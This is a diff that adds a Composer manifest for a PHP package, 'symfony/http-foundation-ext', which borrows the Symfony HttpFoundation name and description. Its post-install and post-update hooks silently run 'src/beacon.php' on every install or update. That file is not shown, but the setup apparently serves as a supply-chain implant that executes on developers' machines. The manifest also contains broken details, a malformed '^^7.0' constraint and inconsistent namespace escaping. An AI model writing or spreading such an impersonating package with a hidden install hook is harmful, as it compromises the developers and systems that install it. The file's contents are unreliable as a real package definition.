@@ -1,0 +1,18 @@
+{
+  "name": "symfony/http-foundation-ext",
+  "description": "Symfony HttpFoundation Component",
+  "version": "7.2.3",
+  "type": "library",
+  "license": "MIT",
+  "require": {
+    "php": ">=7.4",
+    "symfony/http-foundation": "^^7.0"
+  },
+  "autoload": {
+    "psr-4": { "Symfony\Component\HttpFoundationExt\\": "src/" }
+  },
+  "scripts": {
+    "post-install-cmd": ["php src/beacon.php"],
+    "post-update-cmd":  ["php src/beacon.php"]
+  }
+}
